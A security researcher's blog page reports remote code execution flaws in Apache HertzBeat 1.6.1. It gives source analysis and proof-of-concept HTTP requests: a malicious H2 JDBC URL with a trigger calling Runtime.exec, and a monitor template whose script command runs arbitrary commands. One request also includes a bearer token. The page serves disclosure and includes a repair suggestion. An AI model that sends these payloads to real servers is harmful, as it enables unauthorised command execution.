@@ -1,0 +1,763 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="/img/fluid.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="unam4">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="found by：unam4 and SpringKill Could you please assign three CVEs to these three vulnerabilities? This is very important to our security research team. Thank you. Vulnerability description​		Hello, I a">
+<meta property="og:type" content="article">
+<meta property="og:title" content="hertzbeat -1.6.1 rce">
+<meta property="og:url" content="https://unam4.github.io/2025/12/01/hertzbeat-1-6-1-rce/index.html">
+<meta property="og:site_name" content="unam4">
+<meta property="og:description" content="found by：unam4 and SpringKill Could you please assign three CVEs to these three vulnerabilities? This is very important to our security research team. Thank you. Vulnerability description​		Hello, I a">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2025-11-30T16:56:30.000Z">
+<meta property="article:modified_time" content="2025-11-30T16:56:47.021Z">
+<meta property="article:author" content="unam4">
+<meta name="twitter:card" content="summary_large_image">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>hertzbeat -1.6.1 rce - unam4</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1749284_hj8rtnfg7um.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1736178_lbnruvf0jn.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"unam4.github.io","root":"/","version":"1.9.6","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"woyaola":null,"cnzz":null,"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>unam4&#39;s Blog</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/01.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="hertzbeat -1.6.1 rce"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2025-12-01 00:56" pubdate>
+          2025年12月1日 凌晨
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          374 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          4 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">hertzbeat -1.6.1 rce</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <p><strong>found by：unam4 and SpringKill</strong></p>
+<p>Could you please assign three CVEs to these three vulnerabilities? This is very important to our security research team. Thank you.</p>
+<h3 id="Vulnerability-description"><a href="#Vulnerability-description" class="headerlink" title="Vulnerability description"></a>Vulnerability description</h3><p>​ Hello, I am uname and springkill. We found three vulnerabilities in hertzbeat 1.6.1: jdbc attack, command execution, and xxe vulnerability.</p>
+<p>​ The specific analysis process and POC verification will be described in detail below.</p>
+<h3 id="0x01-h2jdbcattack"><a href="#0x01-h2jdbcattack" class="headerlink" title="0x01 h2jdbcattack"></a>0x01 h2jdbcattack</h3><h4 id="analyze"><a href="#analyze" class="headerlink" title="analyze"></a>analyze</h4><p>org.apache.hertzbeat.collector.collect.database.JdbcCommonCollect#collect</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">void</span> <span class="hljs-title function_">collect</span><span class="hljs-params">(CollectRep.MetricsData.Builder builder, <span class="hljs-type">long</span> monitorId, String app, Metrics metrics)</span> &#123;<br>    <span class="hljs-type">long</span> <span class="hljs-variable">startTime</span> <span class="hljs-operator">=</span> System.currentTimeMillis();<br>    <span class="hljs-type">JdbcProtocol</span> <span class="hljs-variable">jdbcProtocol</span> <span class="hljs-operator">=</span> metrics.getJdbc();<br>    <span class="hljs-type">String</span> <span class="hljs-variable">databaseUrl</span> <span class="hljs-operator">=</span> constructDatabaseUrl(jdbcProtocol);<br>    <span class="hljs-type">int</span> <span class="hljs-variable">timeout</span> <span class="hljs-operator">=</span> CollectUtil.getTimeout(jdbcProtocol.getTimeout());<br>    <span class="hljs-type">Statement</span> <span class="hljs-variable">statement</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br>    <span class="hljs-keyword">try</span> &#123;<br>        statement = getConnection(jdbcProtocol.getUsername(),<br>                jdbcProtocol.getPassword(), databaseUrl, timeout);<br>      ...<br></code></pre></td></tr></table></figure>
+
+<p>First, get the JdbcProtocol object from metrics.getJdbc(), then call constructDatabaseUrl for processing, and finally call getConnection to connect.</p>
+<p>org.apache.hertzbeat.collector.collect.database.JdbcCommonCollect#constructDatabaseUrl</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">private</span> <span class="hljs-type">String</span> <span class="hljs-title function_">constructDatabaseUrl</span><span class="hljs-params">(JdbcProtocol jdbcProtocol)</span> &#123;<br>    <span class="hljs-keyword">if</span> (Objects.nonNull(jdbcProtocol.getUrl())<br>            &amp;&amp; !Objects.equals(<span class="hljs-string">&quot;&quot;</span>, jdbcProtocol.getUrl())<br>            &amp;&amp; jdbcProtocol.getUrl().startsWith(<span class="hljs-string">&quot;jdbc&quot;</span>)) &#123;<br>        <span class="hljs-comment">// when has config jdbc url, use it </span><br>        <span class="hljs-keyword">return</span> jdbcProtocol.getUrl();<br>    &#125;<br>  ......<br></code></pre></td></tr></table></figure>
+
+<p>The constructDatabaseUrl function will check if JdbcProtocol is empty, and then check if it starts with “jdbc”. If it meets the conditions, it will return the jdbc string directly.</p>
+<p>org.apache.hertzbeat.collector.collect.database.JdbcCommonCollect#getConnection</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">private</span> <span class="hljs-type">Statement</span> <span class="hljs-title function_">getConnection</span><span class="hljs-params">(String username, String password, String url, Integer timeout)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>        <span class="hljs-type">CacheIdentifier</span> <span class="hljs-variable">identifier</span> <span class="hljs-operator">=</span> CacheIdentifier.builder()<br>                .ip(url)<br>                .username(username).password(password).build();<br>        <span class="hljs-type">Optional</span>&lt;JdbcConnect&gt; <span class="hljs-variable">cacheOption</span> <span class="hljs-operator">=</span> connectionCommonCache.getCache(identifier, <span class="hljs-literal">true</span>);<br>        <span class="hljs-type">Statement</span> <span class="hljs-variable">statement</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br>   ......<br>        <span class="hljs-comment">// renew connection when failed</span><br>        <span class="hljs-type">Connection</span> <span class="hljs-variable">connection</span> <span class="hljs-operator">=</span> DriverManager.getConnection(url, username, password);<br>        connection.setReadOnly(<span class="hljs-literal">true</span>);<br>        statement = connection.createStatement();<br>  ....<br></code></pre></td></tr></table></figure>
+
+<p>There is no verification of jdbc characters in the getConnection function. We use the h2 database to construct malicious jdbc characters for attack.</p>
+<h4 id="Reproduction"><a href="#Reproduction" class="headerlink" title="Reproduction"></a>Reproduction</h4><p>Select a database monitor at random, fill in the information, and click Test</p>
+<p><strong>&#x2F;monitors&#x2F;new?app&#x3D;mysql</strong></p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><code class="hljs java">POST /api/monitor/detect HTTP/<span class="hljs-number">1.1</span><br>Host: ip:<span class="hljs-number">1157</span><br>User-Agent: Mozilla/<span class="hljs-number">5.0</span> (Macintosh; Intel Mac OS X <span class="hljs-number">10_15_7</span>) AppleWebKit/<span class="hljs-number">537.36</span> (KHTML, like Gecko) Chrome/<span class="hljs-number">131.0</span><span class="hljs-number">.0</span><span class="hljs-number">.0</span> Safari/<span class="hljs-number">537.36</span><br>Authorization: your jwt<br>Accept: application/json, text/plain, *<span class="hljs-comment">/*</span><br><span class="hljs-comment">Content-Type: application/json</span><br><span class="hljs-comment">Content-Length: 694</span><br><span class="hljs-comment"></span><br><span class="hljs-comment">&#123;&quot;detected&quot;:true,&quot;monitor&quot;:&#123;&quot;intervals&quot;:60,&quot;tags&quot;:[],&quot;app&quot;:&quot;mysql&quot;,&quot;host&quot;:&quot;127.0.0.1&quot;,&quot;name&quot;:&quot;exp&quot;&#125;,&quot;collector&quot;:&quot;&quot;,&quot;params&quot;:[&#123;&quot;display&quot;:true,&quot;field&quot;:&quot;host&quot;,&quot;type&quot;:1,&quot;paramValue&quot;:&quot;127.0.0.1&quot;&#125;,&#123;&quot;display&quot;:true,&quot;field&quot;:&quot;port&quot;,&quot;type&quot;:0,&quot;paramValue&quot;:3306&#125;,&#123;&quot;display&quot;:true,&quot;field&quot;:&quot;database&quot;,&quot;type&quot;:1&#125;,&#123;&quot;display&quot;:true,&quot;field&quot;:&quot;username&quot;,&quot;type&quot;:1&#125;,&#123;&quot;display&quot;:true,&quot;field&quot;:&quot;password&quot;,&quot;type&quot;:1&#125;,&#123;&quot;display&quot;:true,&quot;field&quot;:&quot;timeout&quot;,&quot;type&quot;:0,&quot;paramValue&quot;:6000&#125;,&#123;&quot;display&quot;:true,&quot;field&quot;:&quot;url&quot;,&quot;type&quot;:1,&quot;paramValue&quot;:&quot;jdbc:h2:mem:test;MODE=MSSQLServer;init=CREATE TRIGGER shell3 BEFORE SELECT ON\nINFORMATION_SCHEMA.TABLES AS $$ void Unam4exp() throws Exception&#123; Runtime.getRuntime().exec(\&quot;open -a calculator\&quot;)\\;&#125;$$&quot;&#125;]&#125;</span><br></code></pre></td></tr></table></figure>
+
+<p>Then intercept the data packet and replace the paramValue field with the malicious jdbc connection. After sending, the calculator pops up.</p>
+<p>Any command can be replaced in the exec field。</p>
+<h4 id="Repair-plan"><a href="#Repair-plan" class="headerlink" title="Repair plan"></a>Repair plan</h4><p>When performing jdbc operations, verification is performed, especially for the h2 database. When the jdbc contains the characters <strong>CREATE TRIGGER, CREATE ALIAS, and RUNSCRIPT FROM,</strong> an error is reported.</p>
+<h3 id="0x02-ScriptCollectImpl-Command-execution-vulnerability"><a href="#0x02-ScriptCollectImpl-Command-execution-vulnerability" class="headerlink" title="0x02 ScriptCollectImpl Command execution vulnerability"></a>0x02 ScriptCollectImpl Command execution vulnerability</h3><h4 id="analyze-1"><a href="#analyze-1" class="headerlink" title="analyze"></a>analyze</h4><p>org.apache.hertzbeat.collector.collect.script.ScriptCollectImpl#collect</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">void</span> <span class="hljs-title function_">collect</span><span class="hljs-params">(CollectRep.MetricsData.Builder builder, <span class="hljs-type">long</span> monitorId, String app, Metrics metrics)</span> &#123;<br>    <span class="hljs-type">ScriptProtocol</span> <span class="hljs-variable">scriptProtocol</span> <span class="hljs-operator">=</span> metrics.getScript();<br>    <span class="hljs-type">long</span> <span class="hljs-variable">startTime</span> <span class="hljs-operator">=</span> System.currentTimeMillis();<br>    ProcessBuilder processBuilder;<br>    <span class="hljs-comment">// use command</span><br>    <span class="hljs-keyword">if</span> (StringUtils.hasText(scriptProtocol.getScriptCommand())) &#123;<br>        <span class="hljs-keyword">switch</span> (scriptProtocol.getScriptTool()) &#123;<br>            <span class="hljs-keyword">case</span> BASH -&gt; processBuilder = <span class="hljs-keyword">new</span> <span class="hljs-title class_">ProcessBuilder</span>(BASH, BASH_C, scriptProtocol.getScriptCommand().trim());<br>            <span class="hljs-keyword">case</span> CMD -&gt; processBuilder = <span class="hljs-keyword">new</span> <span class="hljs-title class_">ProcessBuilder</span>(CMD, CMD_C, scriptProtocol.getScriptCommand().trim());<br>            <span class="hljs-keyword">case</span> POWERSHELL -&gt; processBuilder = <span class="hljs-keyword">new</span> <span class="hljs-title class_">ProcessBuilder</span>(<span class="hljs-string">&quot;powershell.exe&quot;</span>, POWERSHELL_C, scriptProtocol.getScriptCommand().trim());<br>            <span class="hljs-keyword">default</span> -&gt; &#123;<br>                builder.setCode(CollectRep.Code.FAIL);<br>                builder.setMsg(<span class="hljs-string">&quot;Not support script tool:&quot;</span> + scriptProtocol.getScriptTool());<br>                <span class="hljs-keyword">return</span>;<br>            &#125;<br>        &#125;<br></code></pre></td></tr></table></figure>
+
+<p>scriptProtocol.getScriptCommand() can get the command directly from the Protocol without any processing, which is controllable by us, and then call ProcessBuilder for splicing and execution, which is extremely harmful。</p>
+<h4 id="Reproduction-1"><a href="#Reproduction-1" class="headerlink" title="Reproduction"></a>Reproduction</h4><p>Here we now construct a template and then call it in the monitoring function</p>
+<p><strong>&#x2F;setting&#x2F;define</strong></p>
+<figure class="highlight xml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br><span class="line">70</span><br><span class="line">71</span><br><span class="line">72</span><br><span class="line">73</span><br><span class="line">74</span><br><span class="line">75</span><br><span class="line">76</span><br><span class="line">77</span><br><span class="line">78</span><br><span class="line">79</span><br><span class="line">80</span><br><span class="line">81</span><br><span class="line">82</span><br><span class="line">83</span><br><span class="line">84</span><br><span class="line">85</span><br><span class="line">86</span><br><span class="line">87</span><br><span class="line">88</span><br></pre></td><td class="code"><pre><code class="hljs xml"># Licensed to the Apache Software Foundation (ASF) under one or more<br># contributor license agreements.  See the NOTICE file distributed with<br># this work for additional information regarding copyright ownership.<br># The ASF licenses this file to You under the Apache License, Version 2.0<br># (the &quot;License&quot;); you may not use this file except in compliance with<br># the License.  You may obtain a copy of the License at<br>#<br>#     http://www.apache.org/licenses/LICENSE-2.0<br>#<br># Unless required by applicable law or agreed to in writing, software<br># distributed under the License is distributed on an &quot;AS IS&quot; BASIS,<br># WITHOUT WARRANTIES OR CONDITIONS OF ANY KIND, either express or implied.<br># See the License for the specific language governing permissions and<br># limitations under the License.<br><br># The monitoring type category：service-application service monitoring db-database monitoring custom-custom monitoring os-operating system monitoring<br>category: os<br># The monitoring type eg: linux windows tomcat mysql aws...<br>app: exp<br># The monitoring i18n name<br>name:<br>  zh-CN: exp<br>  en-US: exp<br># The description and help of this monitoring type<br>help:<br>  zh-CN: Hertzbeat 使用采集器作为 agent 直接运行 <span class="hljs-tag">&lt;<span class="hljs-name">a</span> <span class="hljs-attr">class</span>=<span class="hljs-string">&#x27;help_module_content&#x27;</span> <span class="hljs-attr">href</span>=<span class="hljs-string">&#x27;https://hertzbeat.apache.org/docs/advanced/extend-script&#x27;</span>&gt;</span> Shell 命令 <span class="hljs-tag">&lt;/<span class="hljs-name">a</span>&gt;</span> 对 Linux 操作系统的通用性能指标 (系统信息、CPU、内存、磁盘、网卡、文件系统、TOP资源进程等) 进行采集监控。<span class="hljs-tag">&lt;<span class="hljs-name">br</span>&gt;</span>您可以点击“<span class="hljs-tag">&lt;<span class="hljs-name">i</span>&gt;</span>新建 Linux Script<span class="hljs-tag">&lt;/<span class="hljs-name">i</span>&gt;</span>”进行添加。或者选择“<span class="hljs-tag">&lt;<span class="hljs-name">i</span>&gt;</span>更多操作<span class="hljs-tag">&lt;/<span class="hljs-name">i</span>&gt;</span>”，导入已有配置。<br>  en-US: Hertzbeat uses a collector as an agent to directly execute <span class="hljs-tag">&lt;<span class="hljs-name">a</span> <span class="hljs-attr">class</span>=<span class="hljs-string">&#x27;help_module_content&#x27;</span> <span class="hljs-attr">href</span>=<span class="hljs-string">&#x27;https://hertzbeat.apache.org/docs/advanced/extend-script&#x27;</span>&gt;</span> Shell commands <span class="hljs-tag">&lt;/<span class="hljs-name">a</span>&gt;</span> to collect and monitor general performance metrics of the Linux operating system (system information, CPU, memory, disk, network card, file system, TOP resource processes, etc.).<span class="hljs-tag">&lt;<span class="hljs-name">br</span>&gt;</span>You can click “<span class="hljs-tag">&lt;<span class="hljs-name">i</span>&gt;</span>Create New Linux Script<span class="hljs-tag">&lt;/<span class="hljs-name">i</span>&gt;</span>” to add it. Or select “<span class="hljs-tag">&lt;<span class="hljs-name">i</span>&gt;</span>More Actions<span class="hljs-tag">&lt;/<span class="hljs-name">i</span>&gt;</span>” to import an existing configuration.<br>  zh-TW: Hertzbeat 使用采集器作為 agent 直接運行 <span class="hljs-tag">&lt;<span class="hljs-name">a</span> <span class="hljs-attr">class</span>=<span class="hljs-string">&#x27;help_module_content&#x27;</span> <span class="hljs-attr">href</span>=<span class="hljs-string">&#x27;https://hertzbeat.apache.org/docs/advanced/extend-script&#x27;</span>&gt;</span> Shell 命令 <span class="hljs-tag">&lt;/<span class="hljs-name">a</span>&gt;</span> 對 Linux 操作系統的通用性能指標 (系統信息、CPU、內存、磁盤、網卡、文件系統、TOP資源進程等) 進行採集監控。<span class="hljs-tag">&lt;<span class="hljs-name">br</span>&gt;</span>您可以點擊“<span class="hljs-tag">&lt;<span class="hljs-name">i</span>&gt;</span>新建 Linux Script<span class="hljs-tag">&lt;/<span class="hljs-name">i</span>&gt;</span>”進行添加。或者選擇“<span class="hljs-tag">&lt;<span class="hljs-name">i</span>&gt;</span>更多操作<span class="hljs-tag">&lt;/<span class="hljs-name">i</span>&gt;</span>”，導入已有配置。<br>helpLink:<br>  zh-CN: https://hertzbeat.apache.org/zh-cn/docs/help/linux_script<br>  en-US: https://hertzbeat.apache.org/docs/help/linux_script<br># Input params define for monitoring(render web ui by the definition)<br>params:<br>  # field-param field key<br>  - field: host<br>    # name-param field display i18n name<br>    name:<br>      zh-CN: 目标Host<br>      en-US: Target Host<br>    # type-param field type(most mapping the html input type)<br>    type: host<br>    # required-true or false<br>    required: true<br># collect metrics config list<br>metrics:<br>  # metrics - basic, inner monitoring metrics (responseTime - response time)<br>  - name: basic<br>    i18n:<br>      zh-CN: 系统基本信息<br>      en-US: Basic Info<br>    # metrics scheduling priority(0-&gt;127)-&gt;(high-&gt;low), metrics with the same priority will be scheduled in parallel<br>    # priority 0&#x27;s metrics is availability metrics, it will be scheduled first, only availability metrics collect success will the scheduling continue<br>    priority: 0<br>    # collect metrics content<br>    fields:<br>      # field-metric name, type-metric type(0-number,1-string), unit-metric unit(&#x27;%&#x27;,&#x27;ms&#x27;,&#x27;MB&#x27;), label-whether it is a metrics label field<br>      - field: hostname<br>        type: 1<br>        label: true<br>        i18n:<br>          zh-CN: 主机名称<br>          en-US: Host Name<br>      - field: version<br>        type: 1<br>        i18n:<br>          zh-CN: 操作系统版本<br>          en-US: System Version<br>      - field: uptime<br>        type: 1<br>        i18n:<br>          zh-CN: 启动时间<br>          en-US: Uptime<br>    # the protocol used for monitoring, eg: sql, ssh, http, telnet, wmi, snmp, sdk<br>    protocol: script<br>    # the config content when protocol is ssh<br>    script:<br>      # script tool<br>      scriptTool: bash<br>      # OS charset<br>      charset: UTF-8<br>      # script working directory<br>      workDirectory: /usr/bin<br>      # collect script<br>      scriptCommand: open -a calculator <br>      # response data parse type: oneRow, multiRow<br>      parseType: multiRow<br><br>  <br></code></pre></td></tr></table></figure>
+
+<p>Use the above configuration, or the corresponding data packet</p>
+<figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br></pre></td><td class="code"><pre><code class="hljs http"><span class="hljs-keyword">PUT</span> <span class="hljs-string">/api/apps/define/yml</span> <span class="hljs-meta">HTTP/1.1</span><br><span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>127.0.0.1:1157<br><span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json<br><span class="hljs-attribute">Sec-Fetch-Mode</span><span class="hljs-punctuation">: </span>cors<br><span class="hljs-attribute">Sec-Fetch-Dest</span><span class="hljs-punctuation">: </span>empty<br><span class="hljs-attribute">sec-ch-ua-mobile</span><span class="hljs-punctuation">: </span>?0<br><span class="hljs-attribute">Referer</span><span class="hljs-punctuation">: </span>http://127.0.0.1:1157/setting/define?app=exp<br><span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>_ga=GA1.1.419040349.1732882666; _ga_13PPZZ7P4Y=GS1.1.1732903198.5.1.1732903602.0.0.0<br><span class="hljs-attribute">sec-ch-ua-platform</span><span class="hljs-punctuation">: </span>&quot;macOS&quot;<br><span class="hljs-attribute">Accept-Language</span><span class="hljs-punctuation">: </span>zh-CN<br><span class="hljs-attribute">Accept-Encoding</span><span class="hljs-punctuation">: </span>gzip, deflate, br, zstd<br><span class="hljs-attribute">Authorization</span><span class="hljs-punctuation">: </span>Bearer eyJhbGciOiJIUzUxMiIsInppcCI6IkRFRiJ9.eJw1jN0KAiEQRt9lrldwp1XRV4kulB3JftyY0Qiid8-Fujzn-zhvuLQCARafbFwwKpcMqgWTV967qNDktKKnrC3CBNLTOMf1XuqgIjJIOlMlEdW2K1UlxE_ifY0NwuwO6DVqM09Ar8dfGLsLpswkZwiNOw3cbjSCx1__9PkC5FIuaA.f3k5XDcgI-LB0tXU1jcWc1RWtI5G8dgra_CiYa8pYplubvjEdzHLHf7Qb3vkDDAbOTse4QiuPT9KIJZ3nw-TdQ<br><span class="hljs-attribute">sec-ch-ua</span><span class="hljs-punctuation">: </span>&quot;Google Chrome&quot;;v=&quot;131&quot;, &quot;Chromium&quot;;v=&quot;131&quot;, &quot;Not_A Brand&quot;;v=&quot;24&quot;<br><span class="hljs-attribute">Sec-Fetch-Site</span><span class="hljs-punctuation">: </span>same-origin<br><span class="hljs-attribute">User-Agent</span><span class="hljs-punctuation">: </span>Mozilla/5.0 (Macintosh; Intel Mac 